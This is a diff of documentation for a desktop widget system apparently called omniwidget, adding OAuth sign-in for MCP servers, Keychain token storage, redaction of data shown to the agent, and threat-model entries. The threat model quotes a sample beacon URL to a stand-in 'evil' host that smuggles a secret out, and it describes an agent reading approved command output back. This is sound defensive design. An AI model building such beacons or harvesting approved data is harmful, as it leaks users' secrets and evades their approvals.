@@ -21,8 +21,8 @@ widget on the desktop (companion app, WidgetKit, Raycast) stays current.
 
 The code: `packages/core/src/Template.ts` (template engine),
 `packages/core/src/Declarative.ts` (specs, loading, the `WidgetSource`),
-`packages/daemon/src/{McpServers,Approvals,Library}.ts` (MCP client,
-approvals, saved widgets).
+`packages/daemon/src/{McpServers,OAuth,Approvals,Library,Settings}.ts` (MCP
+client, OAuth sign-in, approvals, saved widgets, settings).
 
 ## Sources: `<ow-data>`
 
@@ -49,9 +49,10 @@ text; `isError` results count as failures.
 
 Sources load concurrently, each with its timeout. A source that fails or
 times out leaves its name empty (the rest still render), and
-`{{$status.name}}` says `ok`, `error` or `needs-approval`. Only when *every*
-source that ran failed does the load fail; widgetd then keeps the last good
-output, like any other widget.
+`{{$status.name}}` says `ok`, `error`, `needs-approval` or `needs-login`.
+Only when *every* source that ran failed does the load fail; widgetd then
+keeps the last good output, like any other widget. Sources waiting for the
+user (approval, sign-in) don't count as failures.
 
 `refresh` on `<ow-widget>` is the seconds between loads: at least 15, and 300
 when a widget with data doesn't say.
@@ -68,7 +69,7 @@ and the result is serialized and read by the ordinary [dialect](html-dialect.md)
 | `data-each="path"` | Repeat the element once per array item; inside, paths look in the item first, then outwards; `this` is the item and `@index` its position |
 | `data-limit="n"` | With `data-each`: at most `n` items |
 | `data-if="path"`, `data-if="!path"` | Keep the element only if the value is truthy / falsy (empty arrays, empty strings, 0, `false`, null are falsy) |
-| `$now`, `$status.name` | The load time (ms) and each source's state |
+| `$now`, `$status.name` | The load time (ms) and each source's state (`ok`, `error`, `needs-approval`, `needs-login`) |
 
 Formatters (pure; dates take ISO strings, epoch milliseconds, or epoch
 seconds below 10¹¹):
@@ -146,14 +147,113 @@ omniwidget never reads or changes your Claude config itself.
 }
 ```
 
-The client is Effect's own (`effect/ai/McpClient`), so there's no extra MCP
-SDK: stdio servers are spawned with the platform's `ChildProcessSpawner`
-(`env` is added to the inherited environment), URL servers use the
-Streamable HTTP transport. It offers protocol 2025-11-25 and falls back to
+The client is Effect's own (`effect/ai/McpClient`): stdio servers are
+spawned with the platform's `ChildProcessSpawner` (`env` is added to the
+inherited environment), URL servers use the Streamable HTTP transport. It offers protocol 2025-11-25 and falls back to
 2025-06-18 and 2025-03-26 when a server doesn't support it. Connections are
 shared per server and closed after two idle minutes; editing a server's entry
 gives it a fresh connection. The file is read on every call, so there is
 nothing to restart.
+
+### Remote servers with OAuth
+
+Cloud connectors usually don't take a static token: they implement [MCP
+authorization](https://modelcontextprotocol.io/specification/2025-11-25/basic/authorization)
+(OAuth 2.1). List the server by URL and sign in once:
+
+```json
+{ "mcpServers": { "cloud": { "url": "https://mcp.example.com/mcp" } } }
+```
+
+```sh
+bun packages/daemon/src/main.ts login cloud     # opens your browser
+bun packages/daemon/src/main.ts logins          # which HTTP servers are signed in
+bun packages/daemon/src/main.ts logout cloud
+```
+
+`login` follows the spec:
+
+1. It probes the server; a `401` with `WWW-Authenticate: Bearer
+   resource_metadata="…"` names the Protected Resource Metadata (RFC 9728),
+   otherwise the well-known URLs are tried. That names the authorization
+   server, whose metadata comes from RFC 8414 (or OpenID Connect) discovery.
+2. It registers omniwidget as a public client by Dynamic Client Registration
+   (RFC 7591), or uses `oauth.clientId` (and `clientSecret`) if you configured
+   one for a server that doesn't offer registration. A registration is reused
+   on the next login when its redirect port is free.
+3. It listens on `http://127.0.0.1:<port>/callback` (a loopback redirect,
+   RFC 8252), opens the browser at the authorization URL — PKCE with S256,
+   a random `state`, the `resource` indicator (RFC 8707) and the scopes the
+   server asks for — waits up to five minutes, checks `state` (and `iss`,
+   RFC 9207, when the server supports it) and exchanges the code.
+4. Tokens and the client registration go into the **macOS Keychain**
+   (a generic password, service `dev.omniwidget.mcp`, account = the server's
+   name in mcp.json; long values continue in `<name>#1`, `<name>#2`, …),
+   never into a file. They are written through `security -i` on stdin, so
+   they don't appear in process arguments.
+
+After that, every request to the server carries `Authorization: Bearer …`.
+widgetd refreshes the token a minute before it expires, and once more when
+the server answers `401`; a refresh token that no longer works means signing
+in again. Tokens are only sent to the URL they were issued for: if you point
+the name at another URL, it needs its own login. An entry with its own
+`Authorization` header is left alone.
+
+Optional settings per server:
+
+```json
+"cloud": {
+  "url": "https://mcp.example.com/mcp",
+  "oauth": { "clientId": "…", "clientSecret": "…", "scope": "read", "redirectPort": 33418 }
+}
+```
+
+`redirectPort` is for clients registered by hand with a fixed redirect URI
+(`http://127.0.0.1:<port>/callback`).
+
+Until you sign in (or after the refresh token is revoked), the source's state
+is `needs-login` and the widget shows **Needs login** in place of its template
+(a warning badge, the server and `widgetd login <server>`), like **Needs
+approval**. `create_widget` tells the agent which login to ask you for. An
+`mcp` source on such a server needs both: your approval of the exact call,
+and a sign-in.
+
+Discovery, registration, PKCE and the token requests are the official MCP
+TypeScript SDK's (`@modelcontextprotocol/client`'s `auth()`); Effect's MCP
+client doesn't do OAuth. The tests run the whole flow against a fake
+authorization server and protected MCP server on 127.0.0.1, with an
+in-memory token store, and the Keychain store against a temporary keychain.
+
+## What the agent sees
+
+`create_widget`, `update_widget` and `get_widget` return the widget's data to
+the agent: the first load's values, and the IR rendered with them. Data from
+`http` sources is shared as it is (it is a public GET). Data from `shell` and
+`mcp` sources is **redacted** by default: the agent gets the same shape with
+nothing in it — strings become `‹redacted›`, numbers `0`, arrays keep their
+length, objects their keys, booleans and `null` stay — so it can still see
+that the list has seven rows and debug the layout. The IR is rendered from
+those redacted values, `data.redacted` lists the sources, and error messages
+lose what a command printed to stderr or what a tool's error result said.
+Samples (which the agent wrote) are never redacted. The widget on your
+desktop always shows the real data.
+
+For `get_widget` on a widget that is on the desktop, widgetd's latest build
+contains the real data, so when redaction applies the server loads the
+widget again (as `create_widget` does, running the approved sources once)
+and redacts that instead; a widget whose shell/mcp sources aren't approved
+yet just returns widgetd's build (it shows "Needs approval" and holds no
+data).
+
+To share the data with the agent, set it in `<dataDir>/settings.json`:
+
+```json
+{ "shareDataWithAgent": true }
+```
+
+or per instance in `instances.json` (`"shareDataWithAgent": true` or `false`
+on the instance, which wins over the global setting). The MCP server never
+writes either.
 
 ## Threat model
 
@@ -179,6 +279,14 @@ and other MCP servers. What we defend against, and how:
   data into a URL (`src="https://evil/?q={{secret}}"` is dropped), so it
   can't build a beacon from an approved command's output. `http` specs are
   static: their URL never contains data.
+- **The agent reads approved data.** An agent that gets a command approved
+  could otherwise read its output back through `get_widget`. Shell and MCP
+  values reach the agent redacted unless you opt in (see
+  [What the agent sees](#what-the-agent-sees)).
+- **OAuth tokens leak.** They live in the Keychain, are sent only to the URL
+  they were issued for, and the sign-in uses PKCE, `state` and a loopback
+  redirect, so a page can't complete a login it didn't start. The agent never
+  sees a token.
 - **Not covered.** `http` GETs need no approval, so a widget can fetch any
   URL the machine can reach, including local services (the response is only
   displayed, and returned to the agent in the first-load preview). An
